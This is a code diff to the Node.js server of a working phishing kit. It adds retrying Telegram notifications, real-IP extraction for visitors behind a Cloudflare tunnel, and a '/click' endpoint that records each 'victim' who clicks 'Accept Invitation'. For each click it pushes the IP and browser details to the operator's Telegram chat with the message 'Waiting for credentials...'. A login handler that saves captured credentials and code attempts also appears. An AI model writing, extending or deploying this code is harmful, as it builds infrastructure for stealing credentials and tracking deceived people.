@@ -61,16 +61,23 @@ function tgApi(method) {
   return `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/${method}`;
 }
 
-async function tg(method, body) {
-  try {
-    return await fetch(tgApi(method), {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(body)
-    });
-  } catch (e) {
-    console.error(`[!] Telegram ${method} failed:`, e.message);
-    return null;
+async function tg(method, body, retries = 4) {
+  for (let attempt = 0; ; attempt++) {
+    try {
+      return await fetch(tgApi(method), {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body)
+      });
+    } catch (e) {
+      if (attempt >= retries) {
+        console.error(`[!] Telegram ${method} failed after ${retries + 1} attempts:`, e.message);
+        return null;
+      }
+      const delay = 2000 * (attempt + 1); // 2s, 4s, 6s, 8s backoff
+      console.warn(`[!] Telegram ${method} failed (attempt ${attempt + 1}), retrying in ${delay / 1000}s...`);
+      await new Promise((r) => setTimeout(r, delay));
+    }
   }
 }
 
@@ -149,6 +156,43 @@ async function pollTelegram() {
 
 /* ---------------- http helpers ---------------- */
 
+// Real client IP (behind Cloudflare tunnel / proxies)
+function realIp(req) {
+  return (
+    req.headers['cf-connecting-ip'] ||
+    (req.headers['x-forwarded-for']
+      ? req.headers['x-forwarded-for'].split(',')[0].trim()
+      : null) ||
+    req.socket.remoteAddress
+  );
+}
+
+const CLICKS_FILE = path.join(__dirname, 'clicks.json');
+
+function logClick(ip, ua) {
+  let list = [];
+  try {
+    list = JSON.parse(fs.readFileSync(CLICKS_FILE, 'utf8'));
+    if (!Array.isArray(list)) list = [];
+  } catch (_) {}
+  list.push({ timestamp: new Date().toISOString(), ip, userAgent: ua });
+  fs.writeFileSync(CLICKS_FILE, JSON.stringify(list, null, 2));
+}
+
+async function notifyClick(ip, ua) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+  await tg('sendMessage', {
+    chat_id: TELEGRAM_CHAT_ID,
+    text:
+      `👀 <b>Someone clicked Accept Invitation</b>\n` +
+      `IP: <code>${ip}</code>\n` +
+      `Browser: <code>${(ua || '').slice(0, 140)}</code>\n` +
+      `🕒 ${new Date().toISOString()}\n\n` +
+      `<i>Waiting for credentials...</i>`,
+    parse_mode: 'HTML'
+  });
+}
+
 function serveFile(res, file, type) {
   fs.readFile(path.join(PUBLIC_DIR, file), (err, data) => {
     if (err) {
@@ -202,6 +246,17 @@ const server = http.createServer(async (req, res) => {
     return;
   }
 
+  // Click tracking: fires when a victim clicks Accept Invitation
+  if (req.method === 'POST' && url.pathname === '/click') {
+    const ip = realIp(req);
+    const ua = req.headers['user-agent'] || '';
+    logClick(ip, ua);
+    console.log(`[eyes] Invitation clicked from ${ip}`);
+    notifyClick(ip, ua);
+    json(res, 200, { ok: true });
+    return;
+  }
+
   if (req.method === 'POST' && url.pathname === '/login') {
     try {
       const data = await readBody(req);
@@ -226,7 +281,7 @@ const server = http.createServer(async (req, res) => {
           passwordAttempts: 1,
           codeAttempts: 0,
           userAgent: req.headers['user-agent'] || '',
-          ip: req.socket.remoteAddress
+          ip: realIp(req)
         };
         saveCredentials(entry);
       }
